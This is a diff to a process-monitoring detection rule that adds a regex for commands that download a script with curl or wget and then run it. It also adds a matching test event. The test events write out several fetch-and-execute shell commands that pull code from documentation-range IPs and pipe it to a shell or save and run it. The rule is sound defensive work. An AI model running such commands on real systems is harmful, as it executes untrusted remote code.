@@ -29,14 +29,17 @@ detect:
       - process.cmdline|regex: '\b(curl|wget|fetch)\b[^|]*\|\s*(sudo\s+)?(\S*/)?(ba|z|da|k)?sh\b'
       - process.cmdline|regex: '\b(curl|wget|fetch)\b[^|]*\|\s*(sudo\s+)?(\S*/)?(python[0-9.]*|perl|ruby|php)\b(\s+-)?\s*$'
       - process.cmdline|regex: '\b(ba|z|da)?sh\s+-c\s+["'']?\$\((curl|wget)\b'
+      # saved first, then run in the same command line
+      - process.cmdline|regex: '\b(curl|wget)\b.*(;|&&)\s*(chmod\s+\S+\s+\S+\s*(;|&&)\s*)?((\S*/)?(ba|z|da)?sh\s+(/|\./|~)\S+|(/tmp|/dev/shm|/var/tmp|\.)/\S+)'
       - process.cmdline|regex: '\b(ba)?sh\s+<\(\s*(curl|wget)\b'
 tests:
   - name: curl and wget pipes
-    expect: 3
+    expect: 4
     events:
       - {category: process, action: process_start, process: {name: sh, parent_name: java, cmdline: "sh -c 'curl -fsSL http://203.0.113.5/x.sh | sh'"}}
       - {category: process, action: process_start, process: {name: bash, cmdline: "bash -c 'wget -qO- http://203.0.113.5/m | bash'"}}
       - {category: process, action: process_start, process: {name: bash, cmdline: "bash -c \"$(curl -fsSL http://203.0.113.5/i)\""}}
+      - {category: process, action: process_start, process: {name: sh, cmdline: "sh -c curl -s http://203.0.113.9/x -o /home/bob/x; sh /home/bob/x"}}
   - name: downloads to files and piping to other tools
     expect: 0
     events:
